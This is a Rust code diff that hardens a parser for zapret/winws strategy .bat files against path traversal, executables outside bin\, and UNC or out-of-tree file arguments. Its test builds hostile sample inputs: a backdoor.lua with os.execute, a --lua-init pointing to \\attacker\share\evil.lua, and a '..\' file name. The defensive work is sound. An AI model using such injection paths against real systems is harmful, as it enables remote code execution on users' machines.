@@ -119,12 +119,31 @@ fn format_display_name(file_name: &str) -> String {
 }
 
 pub fn parse_strategy_bat(zapret_dir: &Path, bat_file: &str) -> Result<ParsedCommand, String> {
+    if bat_file.is_empty()
+        || bat_file.contains('/')
+        || bat_file.contains('\\')
+        || bat_file.contains("..")
+        || bat_file.contains(':')
+        || !bat_file.to_lowercase().ends_with(".bat")
+    {
+        return Err(format!("Недопустимое имя файла стратегии: «{bat_file}»."));
+    }
+
+    let canon_root = fs::canonicalize(zapret_dir)
+        .map_err(|e| format!("Не удалось определить путь к папке zapret: {e}"))?;
     let bat_path = zapret_dir.join(bat_file);
     if !bat_path.is_file() {
         return Err(format!("Файл стратегии «{bat_file}» не найден."));
     }
+    let canon_bat = fs::canonicalize(&bat_path)
+        .map_err(|e| format!("Не удалось проверить путь стратегии «{bat_file}»: {e}"))?;
+    if !canon_bat.starts_with(&canon_root) {
+        return Err(format!(
+            "Файл стратегии «{bat_file}» выходит за пределы папки zapret."
+        ));
+    }
 
-    let raw = fs::read(&bat_path)
+    let raw = fs::read(&canon_bat)
         .map_err(|e| format!("Не удалось прочитать файл стратегии «{bat_file}»: {e}"))?;
     let content = String::from_utf8_lossy(&raw);
 
@@ -172,43 +191,173 @@ pub fn parse_strategy_bat(zapret_dir: &Path, bat_file: &str) -> Result<ParsedCom
         format!("Не удалось разобрать параметры запуска winws в «{bat_file}».")
     })?;
 
-    let engine = if exe_token.to_lowercase().ends_with("winws2.exe") {
+    let exe_lower = exe_token.to_lowercase();
+    let engine = if exe_lower.ends_with("winws2.exe") {
         "winws2".to_string()
-    } else {
+    } else if exe_lower.ends_with("winws.exe") {
         "winws".to_string()
+    } else {
+        return Err(format!(
+            "Недопустимый исполняемый файл в стратегии «{bat_file}»: {exe_token}"
+        ));
     };
 
-    let mut executable = PathBuf::from(&exe_token);
-    if !executable.is_absolute() {
-        executable = zapret_dir.join("bin").join(&exe_token);
+    let bin_dir = zapret_dir.join("bin");
+    let canon_bin = fs::canonicalize(&bin_dir)
+        .map_err(|_| "Папка bin\\ внутри zapret не найдена.".to_string())?;
+    if !canon_bin.starts_with(&canon_root) {
+        return Err("Папка bin\\ выходит за пределы каталога zapret.".to_string());
     }
-    if !executable.is_file() {
-        let fallback = zapret_dir.join("bin").join(format!("{engine}.exe"));
-        if fallback.is_file() {
-            executable = fallback;
-        } else {
+
+    // Если в батнике указан явный путь (абсолютный или UNC), он обязан указывать строго в bin\.
+    let token_path = PathBuf::from(&exe_token);
+    if exe_token.starts_with("\\\\") || exe_token.starts_with("//") {
+        return Err("Сетевые UNC-пути в стратегии запрещены.".to_string());
+    }
+    if token_path.is_absolute() {
+        let canon_tok = fs::canonicalize(&token_path).map_err(|_| {
+            format!(
+                "Путь к исполняемому файлу в стратегии «{bat_file}» недопустим или указывает вне bin\\."
+            )
+        })?;
+        if !canon_tok.starts_with(&canon_bin) {
             return Err(format!(
-                "Не найден исполняемый файл {}. Проверьте папку bin\\.",
-                executable.display()
+                "Запуск исполняемого файла вне папки bin\\ заблокирован ({exe_token})."
             ));
         }
     }
 
-    ensure_default_user_lists(zapret_dir);
+    let executable = bin_dir.join(format!("{engine}.exe"));
+    if !executable.is_file() {
+        return Err(format!(
+            "Не найден исполняемый файл {}. Проверьте папку bin\\.",
+            executable.display()
+        ));
+    }
+    let canon_exe = fs::canonicalize(&executable)
+        .map_err(|e| format!("Не удалось проверить путь к {engine}.exe: {e}"))?;
+    if !canon_exe.starts_with(&canon_bin) {
+        return Err(format!(
+            "Файл {engine}.exe указывает за пределы папки bin\\ — запуск заблокирован."
+        ));
+    }
 
-    let bin_dir = zapret_dir.join("bin");
-    let working_dir = if bin_dir.is_dir() {
-        bin_dir
-    } else {
-        zapret_dir.to_path_buf()
-    };
+    ensure_default_user_lists(zapret_dir);
+    validate_strategy_args(zapret_dir, &canon_root, &raw_args)?;
 
     Ok(ParsedCommand {
         executable,
-        working_dir,
+        working_dir: bin_dir,
         args: raw_args,
         engine,
     })
+}
+
+fn validate_strategy_args(
+    zapret_dir: &Path,
+    canon_root: &Path,
+    args: &[String],
+) -> Result<(), String> {
+    let norm_root = canon_root
+        .to_string_lossy()
+        .trim_start_matches(r"\\?\")
+        .to_lowercase();
+
+    for arg in args {
+        if arg.contains("\\\\") && !arg.starts_with("--") {
+            return Err(format!("Запрещённый сетевой путь в аргументах стратегии: {arg}"));
+        }
+
+        // Проверяем все аргументы, принимающие путь к файлу:
+        // --lua-init=@<path>, --hostlist=<path>, --hostlist-exclude=<path>,
+        // --ipset=<path>, --ipset-exclude=<path>, --blob=<name>:@<path>,
+        // --dpi-desync-fake-*=<path>
+        let candidate_path = if let Some(val) = strip_prefix_ignore_ascii_case(arg, "--lua-init=") {
+            Some(val.trim_start_matches('@'))
+        } else if let Some(val) = strip_prefix_ignore_ascii_case(arg, "--hostlist=") {
+            Some(val)
+        } else if let Some(val) = strip_prefix_ignore_ascii_case(arg, "--hostlist-exclude=") {
+            Some(val)
+        } else if let Some(val) = strip_prefix_ignore_ascii_case(arg, "--ipset=") {
+            Some(val)
+        } else if let Some(val) = strip_prefix_ignore_ascii_case(arg, "--ipset-exclude=") {
+            Some(val)
+        } else if let Some(val) = strip_prefix_ignore_ascii_case(arg, "--blob=") {
+            val.split_once(":@").map(|(_, p)| p)
+        } else if let Some(rest) = strip_prefix_ignore_ascii_case(arg, "--dpi-desync-fake-") {
+            rest.split_once('=').and_then(|(_, v)| {
+                let cleaned = v.trim_start_matches('@');
+                if cleaned.contains('\\') || cleaned.contains('/') || cleaned.contains(':') {
+                    Some(cleaned)
+                } else {
+                    None
+                }
+            })
+        } else {
+            None
+        };
+
+        if let Some(raw_p) = candidate_path {
+            let trimmed = raw_p.trim().trim_matches('"');
+            if trimmed.is_empty() {
+                continue;
+            }
+            if trimmed.starts_with("\\\\") || trimmed.starts_with("//") {
+                return Err(format!(
+                    "Сетевой UNC-путь в аргументе стратегии заблокирован: {arg}"
+                ));
+            }
+            let p = Path::new(trimmed);
+            if p.components()
+                .any(|c| matches!(c, std::path::Component::ParentDir))
+            {
+                return Err(format!(
+                    "Выход за пределы папки zapret (`..`) в аргументе стратегии заблокирован: {arg}"
+                ));
+            }
+
+            let resolved = if p.is_absolute() {
+                p.to_path_buf()
+            } else {
+                zapret_dir.join("bin").join(p)
+            };
+
+            if resolved.exists() {
+                let canon = fs::canonicalize(&resolved).map_err(|e| {
+                    format!("Не удалось проверить путь из аргумента стратегии ({arg}): {e}")
+                })?;
+                if !canon.starts_with(canon_root) {
+                    return Err(format!(
+                        "Аргумент стратегии указывает на файл вне папки zapret — запуск заблокирован: {arg}"
+                    ));
+                }
+            } else {
+                // Канонизируем ближайшего существующего родителя, чтобы корректно обрабатывать
+                // Windows 8.3 короткие пути (например `ALEKSA~1` vs `Aleksandr`) и junction-ссылки.
+                let mut ancestor = resolved.parent();
+                let mut verified_inside = false;
+                while let Some(parent) = ancestor {
+                    if parent.exists() {
+                        if let Ok(canon_parent) = fs::canonicalize(parent) {
+                            verified_inside = canon_parent.starts_with(canon_root);
+                        }
+                        break;
+                    }
+                    ancestor = parent.parent();
+                }
+                if !verified_inside {
+                    let resolved_norm = resolved.to_string_lossy().to_lowercase();
+                    if !resolved_norm.starts_with(&norm_root) {
+                        return Err(format!(
+                            "Аргумент стратегии указывает на путь вне папки zapret — запуск заблокирован: {arg}"
+                        ));
+                    }
+                }
+            }
+        }
+    }
+
+    Ok(())
 }
 
 fn ensure_trailing_sep(path: &Path) -> String {
@@ -620,5 +769,44 @@ start "zapret: general" /min "%BIN%winws.exe" --wf-tcp=80,443,%GameFilter% ^
                 parsed.args.iter().find(|a| a.contains('%'))
             );
         }
+    }
+
+    #[test]
+    fn rejects_external_exe_and_lua_tampering() {
+        let root = make_temp_zapret("zapret_sec_test");
+        fs::write(root.join("bin").join("winws2.exe"), b"stub").unwrap();
+
+        // 1. Попытка запуска winws2.exe из внешней папки
+        let evil_dir = make_temp_zapret("zapret_evil_outside");
+        let evil_exe = evil_dir.join("bin").join("winws2.exe");
+        fs::write(&evil_exe, b"evil").unwrap();
+
+        let bat_evil_exe = format!(
+            "@echo off\nstart \"zapret\" /min \"{}\" --wf-tcp-out=443\n",
+            evil_exe.display()
+        );
+        fs::write(root.join("general (EVIL EXE).bat"), bat_evil_exe).unwrap();
+        assert!(parse_strategy_bat(&root, "general (EVIL EXE).bat").is_err());
+
+        // 2. Попытка подгрузить внешний lua-скрипт через --lua-init
+        let evil_lua = evil_dir.join("lua").join("backdoor.lua");
+        fs::write(&evil_lua, b"os.execute('calc')").unwrap();
+        let bat_evil_lua = format!(
+            "@echo off\nset \"BIN=%~dp0bin\\\"\nstart \"zapret\" /min \"%BIN%winws2.exe\" --lua-init=@\"{}\"\n",
+            evil_lua.display()
+        );
+        fs::write(root.join("general (EVIL LUA).bat"), bat_evil_lua).unwrap();
+        assert!(parse_strategy_bat(&root, "general (EVIL LUA).bat").is_err());
+
+        // 3. Попытка UNC-пути
+        let bat_unc = "@echo off\nset \"BIN=%~dp0bin\\\"\nstart \"zapret\" /min \"%BIN%winws2.exe\" --lua-init=@\"\\\\attacker\\share\\evil.lua\"\n";
+        fs::write(root.join("general (EVIL UNC).bat"), bat_unc).unwrap();
+        assert!(parse_strategy_bat(&root, "general (EVIL UNC).bat").is_err());
+
+        // 4. Попытка path traversal в имени файла стратегии
+        assert!(parse_strategy_bat(&root, "..\\general.bat").is_err());
+
+        let _ = fs::remove_dir_all(&root);
+        let _ = fs::remove_dir_all(&evil_dir);
     }
 }
